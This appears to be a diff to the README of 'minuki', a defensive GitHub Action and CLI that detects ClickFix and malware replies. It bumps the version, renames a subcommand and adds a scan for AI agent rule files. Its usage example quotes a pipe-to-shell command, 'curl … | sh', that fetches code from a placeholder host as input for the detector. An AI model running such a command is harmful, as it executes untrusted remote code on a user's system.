@@ -68,7 +68,7 @@ jobs:
       (github.event_name == 'issues' && !contains(fromJSON('["OWNER","MEMBER","COLLABORATOR"]'), github.event.issue.author_association))
     steps:
       - name: Inspect and neutralize ClickFix / malware replies
-        uses: tirion-tools/minuki@v0.6.0
+        uses: tirion-tools/minuki@v0.6.1
         with:
           github-token: ${{ secrets.GITHUB_TOKEN }}
           dry-run: "true"
@@ -90,7 +90,7 @@ Because this workflow never checks out repository or PR code, `pull_request_targ
 | `dry-run` | `"false"` | Report planned actions in the job summary without calling moderation APIs. |
 | `allow-domains` | `""` | Comma- or newline-separated HTTPS addresses for your project's own installer scripts: a domain you own (`mytool.dev`) or a scoped repository path (`raw.githubusercontent.com/acme/tool`, `github.com/acme/tool/releases`). Shared hosts without a path are ignored, as are commit hashes, pull request refs, comment attachments, and HTTP URLs. |
 | `sandbox` | `"true"` | Enable the Tier 2 air-gapped Wasm honey-sandbox (`wasmi` POSIX shell + Boa JS VM) for unresolved dynamic obfuscation (`"false"` runs Tier 1 static analysis only). |
-| `version` | `v0.6.0` | Release tag of the prebuilt Linux binary to download and SHA-256 verify. |
+| `version` | `v0.6.1` | Release tag of the prebuilt Linux binary to download and SHA-256 verify. |
 
 ## Outputs
 
@@ -139,7 +139,10 @@ Prebuilt `minuki-linux-x86_64` and `minuki-windows-x86_64.exe` binaries are atta
 
 ```bash
 # Inspect a command or file locally
-minuki inspect "curl -fsSL https://drop.example/p | sh"
+minuki check "curl -fsSL https://drop.example/p | sh"
+
+# Audit local AI coding agent skills & rules (SKILL.md, AGENTS.md, .cursorrules, mcp.json)
+minuki scan-skills
 
 # Install local shell Enter-key pre-exec hooks (Bash, Zsh, Fish, PowerShell)
 minuki install-hooks
